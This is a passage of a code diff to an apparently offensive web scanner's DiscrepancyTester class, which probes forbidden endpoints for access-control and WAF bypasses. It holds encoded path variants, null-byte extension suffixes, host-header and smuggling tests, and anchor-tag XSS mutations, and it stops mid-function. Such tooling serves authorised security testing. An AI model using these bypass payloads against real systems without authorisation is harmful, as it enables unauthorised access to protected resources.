 class DiscrepancyTester:
@@ -2243,7 +3976,11 @@ class DiscrepancyTester:
 
     def __init__(self, target_url: str, forbidden_endpoint: str, session: requests.Session, stack_analyzer: ProgressiveStackAnalyzer):
         self.target_url = target_url.rstrip('/')
-        self.forbidden_endpoint = forbidden_endpoint
+        # Build full URL if only a path was passed (e.g. "/api/Users/")
+        if forbidden_endpoint and not forbidden_endpoint.startswith('http'):
+            self.forbidden_endpoint = self.target_url + forbidden_endpoint
+        else:
+            self.forbidden_endpoint = forbidden_endpoint
         self.session = session
         self.stack_analyzer = stack_analyzer
         self.discrepancies = []
@@ -2253,7 +3990,7 @@ class DiscrepancyTester:
 
         # Additional attributes for advanced tests
         self.parsed_url = urlparse(target_url)
-        self.discovered_forbidden_endpoint = forbidden_endpoint
+        self.discovered_forbidden_endpoint = self.forbidden_endpoint
         self.skip_forbidden_tests = not forbidden_endpoint
 
         # Use auto-detected protocols from stack analyzer
@@ -2267,21 +4004,41 @@ class DiscrepancyTester:
 
         self.chain_map = {'discrepancies': self.discrepancies}  # Alias for compatibility
 
+        # SQLite Learning System — iniettato dall'esterno (ApplicationTraceroute)
+        self.learning_db = None
+        self.scan_id = None
+
+        # Pre-fetch homepage fingerprint to detect path-normalization false positives.
+        # Many path variants (e.g. /admin/..) get normalised by the server to '/'
+        # and return the homepage with a 200, which is NOT a real bypass.
+        self._homepage_fingerprint = self._fetch_homepage_fingerprint()
+
         # === ADVANCED MODULES INITIALIZATION ===
         self.advanced_enabled = ADVANCED_MODULES_AVAILABLE
         self.differential_analyzer = None
         self.semantic_engine = None
         self.attack_planner = None
+        self.intelligent_validator = None
 
         if self.advanced_enabled and forbidden_endpoint:
             try:
                 print("  🧠 Initializing Advanced Bypass Engines...")
 
+                # baseline_samples dinamico da SQLite se disponibile (TASK 4.10)
+                _n_samples = 3
+                if LEARNING_DB_AVAILABLE:
+                    _tmp_db = LearningDB()
+                    _n_samples = int(_tmp_db.get_prior(
+                        f'traceroute.baseline_samples.{_hash_target(target_url)}',
+                        static_fallback=3.0
+                    ))
+                    del _tmp_db
+
                 # ResponseDifferentialAnalyzer with Bayesian inference
                 self.differential_analyzer = ResponseDifferentialAnalyzer(
                     self.session,
                     self.forbidden_endpoint,
-                    baseline_samples=3
+                    baseline_samples=_n_samples
                 )
 
                 # SemanticBypassEngine with evolutionary algorithms
@@ -2290,10 +4047,63 @@ class DiscrepancyTester:
                 # GraphAttackPlanner with game theory
                 self.attack_planner = GraphAttackPlanner()
 
+                # IntelligentBypassValidator for inline confirmation of hits.
+                # Shares the same session and baseline — no extra baseline requests at init.
+                rps = (1.0 / self.rate_limiter.delay) if self.rate_limiter.delay > 0 else 2.0
+                self.intelligent_validator = IntelligentBypassValidator(
+                    session=self.session,
+                    baseline_url=self.forbidden_endpoint,
+                    rate_limit=rps
+                )
+
                 print("  ✅ Advanced engines initialized successfully")
             except Exception as e:
                 print(f"  ⚠️  Advanced engines initialization failed: {str(e)}")
                 self.advanced_enabled = False
+
+    def inject_learning_db(self, learning_db, scan_id: int):
+        """
+        Inietta LearningDB e scan_id in questo tester e in tutti i componenti avanzati.
+        Chiamato da ApplicationTraceroute dopo la costruzione (TASK 4.1, 4.2, 4.5, 4.6, 2.1).
+        """
+        self.learning_db = learning_db
+        self.scan_id = scan_id
+
+        if not learning_db:
+            return
+
+        stack_sig = _build_stack_signature(self.stack_analyzer.stack.get('layers', []))
+
+        # TASK 4.1 — prior bayesiano da SQLite per BayesianBypassInference
+        if self.differential_analyzer and ADVANCED_MODULES_AVAILABLE:
+            prior = learning_db.get_prior(
+                f'traceroute.bayesian.bypass_prior.{stack_sig}',
+                static_fallback=0.05
+            )
+            self.differential_analyzer.bayesian_engine = BayesianBypassInference(
+                prior_probability=prior
+            )
+            # TASK 4.6 — likelihood ratios e scan_id per record osservazioni
+            self.differential_analyzer.learning_db = learning_db
+            self.differential_analyzer.stack_sig = stack_sig
+            self.differential_analyzer.scan_id = scan_id
+
+        # TASK 4.2 — bypassability ceiling dinamico in SemanticBypassEngine
+        if self.semantic_engine:
+            self.semantic_engine.learning_db = learning_db
+            self.semantic_engine._current_stack_sig = stack_sig
+
+        # TASK 4.5 — prior dinamici GraphAttackPlanner
+        if self.attack_planner:
+            self.attack_planner.learning_db = learning_db
+            self.attack_planner.stack_sig = stack_sig
+            if hasattr(self.attack_planner, '_load_dynamic_priors'):
+                self.attack_planner._load_dynamic_priors()
+
+        # TASK 2.1 — soft-block logging in IntelligentBypassValidator
+        if self.intelligent_validator:
+            self.intelligent_validator.learning_db = learning_db
+            self.intelligent_validator.scan_id = scan_id
 
     def generate_unique_markers(self) -> Dict[str, str]:
         """Generate unique markers for tracking requests"""
@@ -2494,6 +4304,7 @@ class DiscrepancyTester:
             self.test_protocol_confusion,
             self.test_encoding_confusion,
             self.test_content_type_confusion,
+            self.test_anchor_tag_mutations,            # <a> tag mutation points (WAF bypass)
             self.test_host_header_attacks,
             # === v4.0 REVOLUTIONARY ADVANCED TESTS ===
             self.test_advanced_response_differential,  # Bayesian + Statistical
@@ -2501,7 +4312,7 @@ class DiscrepancyTester:
             self.test_graph_optimized_attack_chain     # Graph Theory + Game Theory
         ]
 
-        for test in discrepancy_tests:
+        for _test_idx, test in enumerate(discrepancy_tests):
             try:
                 test()
             except Exception as e:
@@ -2638,20 +4449,26 @@ class DiscrepancyTester:
                 # Analyze results for potential bypass or leakage
                 status = response.status_code
                 content_len = len(response.content)
-                
+
                 # Check for bypass (status code change)
-                if status not in [400, 401, 403, 429]:
-                    severity = 'CRITICAL' if status == 200 else 'HIGH'
+                if status not in [400, 401, 403, 404, 429]:
+                    is_confirmed_bypass = status in [200, 201, 202, 204]
+                    severity = 'CRITICAL' if is_confirmed_bypass else 'LOW'
+                    disc_type = 'Header Confusion Bypass' if is_confirmed_bypass else 'Header Confusion Discrepancy'
+                    label = '[~] Discrepancy Confirmed' if is_confirmed_bypass else '[~] Discrepancy (not a bypass)'
+                    if not is_confirmed_bypass and severity == 'LOW':
+                        continue
                     self.discrepancies.append({
-                        'type': 'Header Confusion Bypass',
+                        'type': disc_type,
                         'test_name': test['name'],
                         'forbidden_url': self.forbidden_endpoint,
                         'headers': test['headers'],
                         'response_code': status,
                         'severity': severity,
-                        'evidence': f"Bypassed 403 with status {status}"
+                        'is_confirmed_bypass': is_confirmed_bypass,
+                        'evidence': f"Status changed from 403 to {status}"
                     })
-                    print(f"    [!] Potential Bypass: {test['name']} -> {status}")
+                    print(f"    {label}: {test['name']} -> {status}")
                 
                 # Check for Information Leakage (different response body length)
                 # (Note: self.baseline_forbidden_size should be defined during discovery)
@@ -2685,17 +4502,139 @@ class DiscrepancyTester:
                 
                 # If any method bypasses forbidden
                 if response.status_code not in [401, 403, 405, 429]:
-                    self.discrepancies.append({
-                        'type': 'Method Confusion',
+                    body_len = len(response.content)
+
+                    if method == 'OPTIONS' and response.status_code == 200:
+                        # OPTIONS 200 is normal CORS/preflight behaviour: body is
+                        # typically empty and the response only carries Allow/CORS
+                        # headers.  Only flag as a real bypass when the body is large
+                        # enough to indicate that actual protected content was returned.
+                        is_confirmed_bypass = body_len > 200
+                        discrepancy_type = 'Method Confusion - OPTIONS'
+                        note = (
+                            'OPTIONS returned 200 with a non-trivial body — verify manually'
+                            if is_confirmed_bypass else
+                            'OPTIONS 200 with empty/tiny body: normal preflight, not a bypass'
+                        )
+                    elif method == 'TRACE' and response.status_code == 200:
+                        # TRACE echoes the request back; this is an XST (Cross-Site
+                        # Tracing) risk but does NOT grant access to the protected
+                        # resource, so it is not a 403 bypass.
+                        is_confirmed_bypass = False
+                        discrepancy_type = 'TRACE Enabled (XST risk)'
+                        note = 'TRACE is enabled — Cross-Site Tracing risk; not a 403 bypass'
+                    else:
+                        is_confirmed_bypass = response.status_code in [200, 201, 202, 204]
+                        discrepancy_type = 'Method Confusion'
+                        note = None
+
+                    entry = {
+                        'type': discrepancy_type,
                         'method': method,
                         'forbidden_url': self.forbidden_endpoint,
                         'response_code': response.status_code,
-                        'severity': 'HIGH' if response.status_code == 200 else 'MEDIUM'
-                    })
-                    print(f"    ✅ Discrepancy found: {method} → {response.status_code}")
+                        'response_body_len': body_len,
+                        'severity': 'HIGH' if is_confirmed_bypass else 'LOW',
+                        'is_confirmed_bypass': is_confirmed_bypass,
+                    }
+                    if note:
+                        entry['note'] = note
+                    self.discrepancies.append(entry)
+
+                    label = '~ Discrepancy Confirmed' if is_confirmed_bypass else '~ Discrepancy'
+                    print(f"    {label}: {method} → {response.status_code}")
             except Exception as e:
                 results[method] = f"Error: {str(e)}"
     
+    def _fetch_homepage_fingerprint(self) -> Optional[Dict]:
+        """
+        Fetch the site root to build a fingerprint used for false-positive
+        detection in path normalisation tests.
+
+        Returns a dict with hashes and length, or None on failure.
+        """
+        try:
+            parsed = urlparse(self.forbidden_endpoint or self.target_url)
+            root_url = f"{parsed.scheme}://{parsed.netloc}/"
+            resp = self.session.get(root_url, timeout=5, allow_redirects=True)
+            body = resp.content
+            stripped = re.sub(rb'\s+', b' ', body)
+            return {
+                'url': root_url,
+                'status_code': resp.status_code,
+                'content_length': len(body),
+                'body_hash': hashlib.md5(body).hexdigest(),
+                'body_hash_stripped': hashlib.md5(stripped).hexdigest(),
+            }
+        except Exception:
+            return None
+
+    def _is_homepage_response(self, response: requests.Response) -> bool:
+        """
+        Return True when the response looks like the site homepage.
+
+        Used to filter path-normalisation false positives: variants such as
+        '/admin/..' often get resolved to '/' by the server and return the
+        homepage with HTTP 200 – that is NOT a real bypass.
+
+        Matching strategy (any one is sufficient):
+          1. Exact body MD5 match with the homepage.
+          2. Whitespace-normalised body MD5 match.
+          3. Content-length within 2 % of the homepage length (for dynamically
+             generated pages that embed a timestamp or nonce).
+        """
+        if not self._homepage_fingerprint:
+            return False
+
+        body = response.content
+
+        # 1. Exact hash
+        if hashlib.md5(body).hexdigest() == self._homepage_fingerprint['body_hash']:
+            return True
+
+        # 2. Whitespace-normalised hash
+        stripped_hash = hashlib.md5(re.sub(rb'\s+', b' ', body)).hexdigest()
+        if stripped_hash == self._homepage_fingerprint['body_hash_stripped']:
+            return True
+
+        # 3. Length proximity (±2 %)
+        hp_len = self._homepage_fingerprint['content_length']
+        resp_len = len(body)
+        if hp_len > 0 and abs(resp_len - hp_len) / hp_len <= 0.02:
+            return True
+
+        return False
+
+    # A path variant's response status falls into one of three buckets. Only a
+    # 2xx that serves (non-homepage) content is a real bypass; redirects and
+    # rejections mean the access control held and are noise, not discrepancies.
+    _PATH_BYPASS_CODES = frozenset({200, 201, 202, 204})
+    _PATH_CONTROL_HELD_CODES = frozenset({
+        301, 302, 303, 307, 308,            # redirect / canonicalisation
+        400, 401, 403, 404, 405, 406, 429,  # client rejection
+        500, 501, 502, 503, 504,            # server error / not implemented
+    })
+
+    @staticmethod
+    def _classify_path_variant(status_code):
+        """Classify a path-normalisation variant's response status.
+
+        Returns:
+            'bypass'       — 2xx: the variant served content (candidate bypass;
+                             still subject to the homepage false-positive guard).
+            'control_held' — redirect, client rejection or server error: the
+                             forbidden resource was NOT served, so this is
+                             noise, not a discrepancy. This is what used to spam
+                             the list with 301/302/405/406/501 entries.
+            'anomaly'      — any other unexpected code, surfaced for inspection
+                             but not logged as a confirmed discrepancy.
+        """
+        if status_code in DiscrepancyTester._PATH_BYPASS_CODES:
+            return 'bypass'
+        if status_code in DiscrepancyTester._PATH_CONTROL_HELD_CODES:
+            return 'control_held'
+        return 'anomaly'
+
     def test_path_normalization(self):
         """Test path parsing discrepancies - EXPANDED"""
         print("  🔬 Testing Path Normalization...")
@@ -2703,7 +4642,7 @@ class DiscrepancyTester:
         # Extract path and query from forbidden endpoint
         parsed = urlparse(self.forbidden_endpoint)
         base_path = parsed.path
-        original_query = parsed.query  # Preserve the original query string
+        original_query = parsed.query  # Preserve the forbidden endpoint's query
 
         path_variants = [
             base_path,
@@ -2759,30 +4698,44 @@ class DiscrepancyTester:
             base_path + '%23/',
             base_path + '::$INDEX_ALLOCATION'
         ]
-
+        
         for variant in path_variants:
             try:
-                # Build URL preserving original query string when variant doesn't add its own
+                # Preserve the forbidden endpoint's query string on variants
+                # that do not already introduce their own '?'/'#' sentinel.
                 if original_query and '?' not in variant and '#' not in variant:
                     test_url = f"{parsed.scheme}://{parsed.netloc}{variant}?{original_query}"
                 else:
                     test_url = f"{parsed.scheme}://{parsed.netloc}{variant}"
                 response = self.session.get(test_url, timeout=5, allow_redirects=False)
-                
-                if response.status_code not in [400, 401, 403, 404, 429]:
-                    self.discrepancies.append({
-                        'type': 'Path Normalization',
-                        'original_path': base_path,
-                        'variant': variant,
-                        'test_url': test_url,
-                        'response_code': response.status_code,
-                        'severity': 'HIGH' if response.status_code == 200 else 'MEDIUM'
-                    })
-                    # Show path portion of test_url for clearer output
-                    display_path = urlparse(test_url).path
-                    if urlparse(test_url).query:
-                        display_path += '?' + urlparse(test_url).query
-                    print(f"    ✅ Discrepancy found: {display_path} → {response.status_code}")
+                status = response.status_code
+                kind = self._classify_path_variant(status)
+
+                # Redirects and rejections mean the control held — not a
+                # discrepancy. Dropping them removes the 301/302/405/406/501
+                # noise that used to flood the discrepancy list.
+                if kind == 'control_held':
+                    continue
+
+                is_confirmed_bypass = kind == 'bypass'
+
+                # False-positive guard: a 2xx that serves the homepage is NOT a
+                # bypass – the server simply normalised the path back to '/'.
+                if is_confirmed_bypass and self._is_homepage_response(response):
+                    print(f"    ⚠️  False Positive (homepage served): {variant} → {status}")
+                    continue
+
+                self.discrepancies.append({
+                    'type': 'Path Normalization',
+                    'original_path': base_path,
+                    'variant': variant,
+                    'test_url': test_url,
+                    'response_code': status,
+                    'severity': 'HIGH' if is_confirmed_bypass else 'LOW',
+                    'is_confirmed_bypass': is_confirmed_bypass,
+                })
+                label = '~ Discrepancy Confirmed' if is_confirmed_bypass else '~ Anomaly'
+                print(f"    {label}: {variant} → {status}")
             except Exception as e:
                 pass
     
@@ -2801,14 +4754,17 @@ class DiscrepancyTester:
             response = conn.getresponse()
             
             if response.status not in [403, 401]:
+                is_confirmed_bypass = response.status in [200, 201, 202, 204]
                 self.discrepancies.append({
                     'type': 'Protocol Confusion',
                     'test': 'HTTP/1.0 vs HTTP/1.1',
                     'forbidden_url': self.forbidden_endpoint,
                     'response_code': response.status,
-                    'severity': 'MEDIUM'
+                    'severity': 'MEDIUM' if is_confirmed_bypass else 'LOW',
+                    'is_confirmed_bypass': is_confirmed_bypass,
                 })
-                print(f"    ✅ Discrepancy found: HTTP/1.0 → {response.status}")
+                label = '~ Discrepancy Confirmed' if is_confirmed_bypass else '~ Discrepancy'
+                print(f"    {label}: HTTP/1.0 → {response.status}")
             
             conn.close()
         except Exception as e:
@@ -2853,16 +4809,21 @@ class DiscrepancyTester:
                 test_url = f"{parsed.scheme}://{parsed.netloc}{variant}"
                 response = self.session.get(test_url, timeout=5)
                 
-                if response.status_code not in [403, 401, 400, 429]:
+                if response.status_code not in [403, 401, 400, 404, 429]:
+                    is_confirmed_bypass = response.status_code in [200, 201, 202, 204]
+                    if not is_confirmed_bypass:
+                        continue
                     self.discrepancies.append({
                         'type': 'Encoding Confusion',
                         'original_path': base_path,
                         'encoded_variant': variant,
                         'test_url': test_url,
                         'response_code': response.status_code,
-                        'severity': 'HIGH' if response.status_code == 200 else 'MEDIUM'
+                        'severity': 'HIGH' if is_confirmed_bypass else 'LOW',
+                        'is_confirmed_bypass': is_confirmed_bypass,
                     })
-                    print(f"    ✅ Discrepancy found: encoding bypass → {response.status_code}")
+                    label = '~ Discrepancy Confirmed' if is_confirmed_bypass else '~ Discrepancy'
+                    print(f"    {label}: encoding → {response.status_code}")
             except Exception as e:
                 pass
 
@@ -2923,15 +4884,20 @@ class DiscrepancyTester:
             try:
                 response = self.session.post(self.forbidden_endpoint, headers=headers, data='test', timeout=5)
 
-                if response.status_code not in [403, 401, 405, 429]:
+                if response.status_code not in [403, 401, 404, 405, 429]:
+                    is_confirmed_bypass = response.status_code in [200, 201, 202, 204]
+                    if not is_confirmed_bypass:
+                        continue
                     self.discrepancies.append({
                         'type': 'Content-Type Confusion',
-                        'content_type': headers['Content-Type'],
+                        'content_type': headers.get('Content-Type', ''),
                         'forbidden_url': self.forbidden_endpoint,
                         'response_code': response.status_code,
-                        'severity': 'HIGH' if response.status_code == 200 else 'MEDIUM'
+                        'severity': 'HIGH' if is_confirmed_bypass else 'LOW',
+                        'is_confirmed_bypass': is_confirmed_bypass,
                     })
-                    print(f"    ✅ Discrepancy found: {headers['Content-Type']} → {response.status_code}")
+                    label = '~ Discrepancy Confirmed' if is_confirmed_bypass else '~ Discrepancy'
+                    print(f"    {label}: {headers.get('Content-Type', '')} → {response.status_code}")
             except Exception as e:
                 pass
 
@@ -2991,7 +4957,10 @@ class DiscrepancyTester:
             try:
                 response = self.session.get(self.forbidden_endpoint, headers=headers, timeout=5)
 
-                if response.status_code not in [403, 401, 429]:
+                # 400 Bad Request  → server correctly rejected the malformed Host
+                # 421 Misdirected Request → server correctly refused the wrong-host request
+                # Both are expected security behaviour, not exploitable discrepancies.
+                if response.status_code not in [400, 401, 403, 404, 421, 429]:
                     self.discrepancies.append({
                         'type': 'Host Header Attack',
                         'headers': headers,
@@ -3107,16 +5076,94 @@ class DiscrepancyTester:
         except:
             pass
 
+    def _make_path_encoding_variants(self, path: str) -> List[Tuple[str, str]]:
+        """
+        Generate character-level and structural encoding bypass variants for *path*.
+        All variants are root-relative paths (start with '/') and are tested against
+        the target origin (scheme + host), NOT appended to the forbidden endpoint.
+        """
+        import urllib.parse as _up
+
+        if not path or path == '/':
+            return []
+
+        seen: set = set()
+        variants: List[Tuple[str, str]] = []
+
+        def add(name: str, variant: str) -> None:
+            if variant and variant not in seen and variant != path:
+                seen.add(variant)
+                variants.append((name, variant))
+
+        # --- Character-level: encode first alpha char in all common schemes ---
+        for i, ch in enumerate(path):
+            if ch.isalpha():
+                add('Hex lower',          path[:i] + f'%{ord(ch):02x}' + path[i+1:])
+                add('Hex upper',          path[:i] + f'%{ord(ch):02X}' + path[i+1:])
+                add('Unicode IIS lower',  path[:i] + f'%u{ord(ch):04x}' + path[i+1:])
+                add('Unicode IIS upper',  path[:i] + f'%U{ord(ch):04x}' + path[i+1:])
+                add('Octal',              path[:i] + f'%0{oct(ord(ch))[2:]}' + path[i+1:])
+                add('Decimal',            path[:i] + f'%{ord(ch)}' + path[i+1:])
+                break
+
+        # --- Double / triple encoding of the full path ---
+        single_enc = _up.quote(path, safe='/')
+        double_enc = single_enc.replace('%', '%25')
+        triple_enc = double_enc.replace('%', '%25')
+        add('Double encoded',  double_enc)
+        add('Triple encoded',  triple_enc)
+
+        # --- Slash representation bypasses ---
+        add('Encoded slash',            path.replace('/', '%2f'))
+        add('Double encoded slash',     path.replace('/', '%252f'))
+        add('Backslash encoded',        path.replace('/', '%5c'))
+        add('Backslash double encoded', path.replace('/', '%255c'))
+        add('Unicode division slash',   path.replace('/', '%e2%88%95'))
+        add('Unicode fullwidth slash',  path.replace('/', '%ef%bc%8f'))
+        add('Unicode fraction slash',   path.replace('/', '%e2%81%84'))
+        add('Overlong UTF-8 slash',     path.replace('/', '%c0%af'))
+        add('Overlong UTF-8 dot-slash', path.replace('/', '%c0%ae%c0%ae%c0%af'))
+
+        # --- Dot-segment traversal (only when path has ≥2 segments) ---
+        if '/' in path[1:]:
+            parent, leaf = path.rsplit('/', 1)
+            add('Dot bypass',             parent + '/./' + leaf)
+            add('Dot-dot bypass',         parent + '/../' + leaf)
+            add('Encoded dot-dot',        parent + '/%2e%2e/' + leaf)
+            add('Double encoded dot-dot', parent + '/%252e%252e/' + leaf)
+            add('Mixed dot',              parent + '/.%2e/' + leaf)
+            add('Double slash segment',   path.replace('/', '//'))
+
+        # --- Trailing terminators appended to the path ---
+        for suffix_name, suffix in [
+            ('Null byte',             '%00'),
+            ('Double encoded null',   '%2500'),
+            ('Tab',                   '%09'),
+            ('Newline',               '%0a'),
+            ('CRLF',                  '%0d%0a'),
+            ('Encoded question mark', '%3f'),
+            ('Encoded hash',          '%23'),
+            ('Encoded semicolon',     '%3b'),
+        ]:
+            add(suffix_name + ' append', path + suffix)
+
+        return variants
+
     def test_nested_encoding_confusion(self):
         """Test nested encoding state stack confusion"""
         print("  🔢 Testing Nested Encoding Confusion...")
 
-        # Mixed UTF-8 and UTF-16 BOM switching
+        # Parse the actual forbidden endpoint so all tests target the right path
+        parsed_fe = urlparse(self.forbidden_endpoint)
+        origin = f"{parsed_fe.scheme}://{parsed_fe.netloc}"
+        forbidden_path = parsed_fe.path or '/'
+
+        # Mixed UTF-8 and UTF-16 BOM switching (sent as request body)
         try:
-            payload = b'\xef\xbb\xbf/admin\xff\xfe'
+            bom_payload = b'\xef\xbb\xbf' + forbidden_path.encode() + b'\xff\xfe'
             response = self.session.get(
                 self.forbidden_endpoint,
-                data=payload,
+                data=bom_payload,
                 headers={'Content-Type': 'text/plain'},
                 timeout=5
             )
@@ -3125,8 +5172,9 @@ class DiscrepancyTester:
                 discrepancy = {
                     'type': 'Nested Encoding',
                     'subtype': 'BOM Switching',
-                    'description': 'Mixed BOM encoding accepted',
-                    'payload': 'UTF-8 BOM + /admin + UTF-16 BOM',
+                    'description': f'Mixed BOM encoding accepted for {forbidden_path}',
+                    'payload': f'UTF-8 BOM + {forbidden_path} + UTF-16 BOM',
+                    'forbidden_url': self.forbidden_endpoint,
                     'response_code': response.status_code
                 }
                 self.chain_map['discrepancies'].append(discrepancy)
@@ -3134,72 +5182,65 @@ class DiscrepancyTester:
         except:
             pass
 
-        # Percent-Encoding in Different Bases
-        encoding_variations = [
-            ('Hex Standard', '/%61dmin'),
-            ('Octal', '/%0141dmin'),
-            ('Unicode IIS', '/%u0061dmin'),
-            ('Double Decimal', '/%%36%31dmin'),
-            ('Hex lower', '/%61dmin'),
-            ('Hex upper', '/%41dmin'),
-            ('Hex mixed', '/%4Admin'),
-            ('Incomplete hex', '/%6dmin'),
-            ('Invalid hex tolerated', '/%6Gdmin'),
-            ('Double encoded hex', '/%2561dmin'),
-            ('Triple encoded hex', '/%252561dmin'),
-            ('Double slash', '/%252fadmin'),
-            ('Double dot', '/%252e%252e/admin'),
-            ('Hex + literal', '/%61d%6din'),
-            ('Hex + slash', '/%61d%2fmin'),
-            ('Hex + dot', '/%2e%2e%2fadmin'),
-            ('Mixed case slash', '/%2Fadmin'),
-            ('Unicode IIS', '/%u0061dmin'),
-            ('Unicode uppercase', '/%U0061dmin'),
-            ('Unicode slash', '/%u2215admin'),
-            ('Unicode dot', '/%u002e%u002e%u2215admin'),
-            ('Overlong UTF-8 slash', '/%c0%afadmin'),
-            ('Overlong UTF-8 dot', '/%c0%ae%c0%ae%c0%afadmin'),
-            ('UTF-16 encoded slash', '/%00%2fadmin'),
-            ('UTF-16 encoded dot', '/%00%2e%00%2e%00%2fadmin'),
-            ('Encoded slash', '/%2fadmin'),
-            ('Double encoded slash', '/%252fadmin'),
-            ('Mixed slash', '/%2f%2fadmin'),
-            ('Backslash encoded', '/%5cadmin'),
-            ('Double encoded backslash', '/%255cadmin'),
-            ('Encoded dot', '/%2e/admin'),
-            ('Encoded dot-dot', '/%2e%2e/admin'),
-            ('Double encoded dot-dot', '/%252e%252e/admin'),
-            ('Mixed dot', '/.%2e/admin'),
-            ('Unicode fullwidth slash', '/%ef%bc%8fadmin'),
-            ('Unicode division slash', '/%e2%88%95admin'),
-            ('Unicode fraction slash', '/%e2%81%84admin'),
-            ('Null byte', '/admin%00'),
-            ('Encoded null', '/admin%2500'),
-            ('Tab encoded', '/admin%09'),
-            ('Newline encoded', '/admin%0a'),
-            ('CRLF encoded', '/admin%0d%0a'),
-            ('Encoded question mark', '/admin%3f'),
-            ('Encoded hash', '/admin%23'),
-            ('Encoded semicolon', '/admin%3b'),
-            ('Decimal encoding', '/%97dmin'),
-            ('Octal variant', '/%0141dmin'),
-            ('Mixed octal/hex', '/%0141%64min')
-
-        ]
+        # Percent-Encoding bypass variants derived from the actual forbidden path
+        encoding_variations = self._make_path_encoding_variants(forbidden_path)
 
         for name, path in encoding_variations:
             try:
-                response = self.session.get(f"{self.forbidden_endpoint}{path}", timeout=5)
+                test_url = f"{origin}{path}"
+                response = self.session.get(test_url, timeout=5)
                 if response.status_code == 200:
                     discrepancy = {
                         'type': 'Nested Encoding',
                         'subtype': f'{name} Encoding',
-                        'description': f'{name} encoding decoded to /admin',
+                        'description': f'{name} encoding bypass for {forbidden_path}',
                         'encoded_path': path,
+                        'test_url': test_url,
+                        'forbidden_url': self.forbidden_endpoint,
                         'response_code': response.status_code
                     }
                     self.chain_map['discrepancies'].append(discrepancy)
                     self.log_discovery("Discrepancy", "Encoding", f"{name} encoding accepted")
+            except:
+                pass
+
+        # --- Extension-level suffix bypass mutations ---
+        # Testano mutazioni applicate direttamente sull'endpoint (non su un sub-path).
+        # Coprono il pattern %2500 (double-encoded null byte) documentato su Juice Shop
+        # e su report BBP per file-type filter bypass in Express/nginx.
+        ext_suffix_mutations = [
+            ('Double-encoded null + .md',  '%2500.md'),
+            ('Double-encoded null + .jpg', '%2500.jpg'),
+            ('Raw null byte + .md',        '%00.md'),
+            ('Encoded newline + .md',      '%0a.md'),
+            ('Encoded tab + .md',          '%09.md'),
+            ('Encoded space + .md',        '%20.md'),
+            ('Encoded hash + .md',         '%23.md'),
+            ('Trailing dot',               '.'),
+            ('Trailing dot-dot',           '..'),
+            ('Encoded null only',          '%2500'),
+            ('Encoded null + .html',       '%2500.html'),
+        ]
+
+        for name, suffix in ext_suffix_mutations:
+            try:
+                test_url = f"{self.forbidden_endpoint}{suffix}"
+                response = self.session.get(test_url, timeout=5)
+                if response.status_code == 200:
+                    discrepancy = {
+                        'type': 'Nested Encoding',
+                        'subtype': 'Extension Suffix Bypass',
+                        'description': f'Extension bypass via suffix: {suffix!r}',
+                        'test_url': test_url,
+                        'encoded_path': suffix,
+                        'response_code': response.status_code,
+                        'forbidden_url': self.forbidden_endpoint,
+                        'variant': suffix,
+                        'severity': 'HIGH',
+                    }
+                    self.chain_map['discrepancies'].append(discrepancy)
+                    self.log_discovery("Discrepancy", "Encoding",
+                                       f"Extension suffix bypass ({name}): {test_url}")
             except:
                 pass
 
@@ -3800,13 +5841,19 @@ class DiscrepancyTester:
                         timeout=5
                     )
 
-                if marker in response.text or response.status_code in [400, 413, 414]:
+                marker_echoed = marker in response.text
+                # 400/413/414 = server correctly rejected malformed request → not a vulnerability.
+                # Record only when: marker echoed back, or server gave unexpected 2xx/5xx.
+                unexpected_status = response.status_code in [200, 201, 202, 500, 502, 503]
+                if marker_echoed or unexpected_status:
                     discrepancy = {
                         'type': 'HTTP Smuggling',
                         'test_id': f'smuggling_{i}',
                         'payload': payload,
                         'response_code': response.status_code,
-                        'evidence': marker in response.text
+                        'evidence': marker_echoed,
+                        'severity': 'CRITICAL' if marker_echoed else 'MEDIUM',
+                        'is_confirmed_bypass': marker_echoed,
                     }
                     self.chain_map['discrepancies'].append(discrepancy)
                     self.log_discovery("Discrepancy", "HTTP Smuggling", f"Potential smuggling in test {i}")
@@ -3890,13 +5937,16 @@ class DiscrepancyTester:
             try:
                 response = self.session.get(f"{self.forbidden_endpoint}{encoding['path']}")
 
-                if response.status_code != baseline.status_code:
+                if (baseline.status_code in [401, 403]
+                        and response.status_code in [200, 201, 202, 204]):
                     discrepancy = {
                         'type': 'Encoding Discrepancy',
                         'encoding_name': encoding['name'],
                         'encoded_path': encoding['path'],
                         'baseline_code': baseline.status_code,
-                        'encoded_code': response.status_code
+                        'encoded_code': response.status_code,
+                        'severity': 'HIGH',
+                        'is_confirmed_bypass': True,
                     }
                     self.chain_map['discrepancies'].append(discrepancy)
                     self.log_discovery("Discrepancy", "Encoding", f"{encoding['name']}: {baseline.status_code} vs {response.status_code}")
@@ -3951,6 +6001,7 @@ class DiscrepancyTester:
                 context = ssl.create_default_context()
                 context.check_hostname = False
                 context.verify_mode = ssl.CERT_NONE
+                context.minimum_version = ssl.TLSVersion.TLSv1_2
                 sock = context.wrap_socket(sock, server_hostname=target_host)
 
             sock.connect((target_host, target_port))
@@ -4010,7 +6061,7 @@ class DiscrepancyTester:
 
     def test_timing_race_conditions(self):
         """Test timing-based parser race conditions"""
-        print("  ⏱️ Testing Timing Race Conditions...")
+        print("  ⏱️  Testing Timing Race Conditions...")
 
         try:
             import threading
@@ -4055,6 +6106,120 @@ class DiscrepancyTester:
         except:
             pass
 
+    def test_anchor_tag_mutations(self):
+        """
+        Test WAF bypass using <a> tag mutation points.
+
+        Sends mutated <a href> payloads to the forbidden endpoint as POST body
+        parameters and query parameters. WAFs that pattern-match on fixed strings
+        like '<a href="javascript:' may miss mutations at specific points inside
+        the tag. A 200 response is a confirmed bypass; other status changes are
+        discrepancies worth investigating.
+        """
+        print("  🔗 Testing Anchor Tag Mutation Points...")
+
+        if not ADVANCED_MODULES_AVAILABLE:
+            print("    ⚠ AnchorTagMutationEngine not available (advanced modules missing)")
+            return
+
+        try:
+            engine = AnchorTagMutationEngine()
+        except Exception as e:
+            print(f"    ⚠ Could not initialise AnchorTagMutationEngine: {e}")
+            return
+
+        mutations = engine.generate_all()
+        confirmed = 0
+        discrepancies = 0
+
+        for mutation in mutations:
+            payload = mutation['payload']
+            mp = mutation['mutation_point']
+            desc = mutation['description']
+
+            # Test as POST body parameter
+            try:
+                response = self.session.post(
+                    self.forbidden_endpoint,
+                    data={'input': payload, 'q': payload},
+                    headers={'Content-Type': 'application/x-www-form-urlencoded'},
+                    timeout=5,
+                    allow_redirects=False
+                )
+                status = response.status_code
+                if status not in [400, 401, 403, 404, 429]:
+                    is_confirmed_bypass = status in [200, 201, 202, 203, 204, 205, 206]
+                    if status in [200, 201]:
